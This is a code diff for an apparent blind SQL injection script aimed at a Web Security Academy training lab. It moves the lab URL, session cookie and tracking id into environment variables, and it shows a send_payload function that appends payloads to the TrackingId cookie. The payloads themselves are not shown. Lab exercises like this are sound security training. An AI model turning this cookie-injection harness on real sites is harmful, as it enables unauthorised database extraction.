@@ -1,12 +1,24 @@
+import os
 import requests
 import time
 import string
+from dotenv import load_dotenv
+
+load_dotenv()
 
 charset = string.ascii_lowercase + string.digits + string.punctuation
 
-url = "https://0a160071041d3a098076df8a0005006a.web-security-academy.net/filter?category=Lifestyle"
-session_cookie = "Lc04YTh3NStpYIpxmGMDVcELiaCmYxmf"
-base_tracking_id = "QpnVXZIInGpxxtJi"
+# Loaded from .env — no credentials hardcoded in source
+url = os.getenv("BURT_URL")
+session_cookie = os.getenv("BURT_SESSION")
+base_tracking_id = os.getenv("BURT_TRACKING_ID")
+
+if not all([url, session_cookie, base_tracking_id]):
+    raise SystemExit(
+        "Missing config. Set BURT_URL, BURT_SESSION and BURT_TRACKING_ID in your .env file."
+    )
+
+
 def send_payload(payload):
     cookie = {
         "TrackingId": base_tracking_id + payload,
